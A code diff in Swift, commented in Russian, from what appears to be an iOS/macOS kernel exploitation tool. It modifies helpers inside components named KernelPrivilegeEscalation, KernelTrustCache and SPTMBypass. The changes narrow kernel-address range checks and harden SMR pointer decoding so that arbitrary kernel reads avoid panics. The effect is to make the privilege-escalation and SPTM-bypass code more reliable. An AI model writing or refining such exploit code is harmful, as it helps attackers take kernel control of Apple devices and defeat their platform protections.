@@ -382,13 +382,17 @@ enum KernelPrivilegeEscalation {
             : canonical
     }
 
+    /// Допустимый диапазон адресов ядра (osfmk/mach/arm/vm_param.h): 39 бит
+    /// (KTRR/CTRR/SPTM) — [0xffffffdc00000000, 0xfffffffbffffffff], 42 бита
+    /// (ARM_LARGE_MEMORY) — [0xfffffe0000000000, 0xfffffecfffffffff].
+    /// Адрес вне диапазона — не адрес ядра: чтение по нему валит ядро в
+    /// copy_validate_kernel_addr, поэтому такие значения отбрасываются.
     private static func isKernelPointer(_ value: UInt64, bits: UInt32) -> Bool {
         let canonical = canonicalize(value, bits: bits)
-        let top = canonical >> 32
         if bits == 39 {
-            return canonical != 0 && top >= 0xffffffc0 && top <= 0xfffffff0
+            return canonical >= 0xffffffdc00000000 && canonical <= 0xfffffffbffffffff
         }
-        return canonical != 0 && top >= 0xfffffc00 && top <= 0xfffffeff
+        return canonical >= 0xfffffe0000000000 && canonical <= 0xfffffecfffffffff
     }
 
     /// Декодирует SMR-указатель (proc_ro->p_ucred хранится как SMR_POINTER).
@@ -400,7 +404,12 @@ enum KernelPrivilegeEscalation {
             let compact: UInt64 = 0xffffffffffffc000 & ~smrBit
             let pointer: UInt64 = 0xffffffffffffffe0 & ~smrBit
             if (value & smrBit) == 0 {
-                if value != 0 { value = (value & compact) | smrBit }
+                if value != 0 {
+                    // Малое число — не указатель: компактная ветка иначе даёт
+                    // 0xffffffc000000000, и чтение паникует в copyio.
+                    if (value & 0x3f00000000) == 0 { return 0 }
+                    value = (value & compact) | smrBit
+                }
             } else {
                 value = (value & pointer) | smrBit
             }
@@ -411,7 +420,9 @@ enum KernelPrivilegeEscalation {
         var value = raw & mask
         if (value & sign) == 0 {
             if value == 0 { return 0 }
-            value = (value & ~UInt64(0x3fff) & ~sign) | sign
+            let payload = value & ~UInt64(0x3fff) & ~sign
+            if (payload & 0x1ff00000000) == 0 { return 0 }
+            value = payload | sign
         } else {
             value &= ~UInt64(0x1f)
         }
@@ -1214,11 +1225,10 @@ enum KernelTrustCache {
         if canonical & (UInt64(1) << (bits - 1)) != 0 {
             canonical |= ~mask
         }
-        let top = canonical >> 32
         if bits == 39 {
-            return top >= 0xffffffc0 && top <= 0xfffffff0
+            return canonical >= 0xffffffdc00000000 && canonical <= 0xfffffffbffffffff
         }
-        return top >= 0xfffffc00 && top <= 0xfffffeff
+        return canonical >= 0xfffffe0000000000 && canonical <= 0xfffffecfffffffff
     }
 
     // MARK: Образ Mach-O в памяти ядра (ядро или кекст из fileset)
@@ -2314,6 +2324,9 @@ enum SPTMBypass {
     private static func isKernelAddress(_ raw: UInt64, kernelBase: UInt64) -> Bool {
         guard raw != 0, kernelBase != 0 else { return false }
         let canonical = canonicalPointer(raw, kernelBase: kernelBase)
-        return (canonical >> 48) == 0xffff
+        if pointerBits(kernelBase: kernelBase) == 39 {
+            return canonical >= 0xffffffdc00000000 && canonical <= 0xfffffffbffffffff
+        }
+        return canonical >= 0xfffffe0000000000 && canonical <= 0xfffffecfffffffff
     }
 }
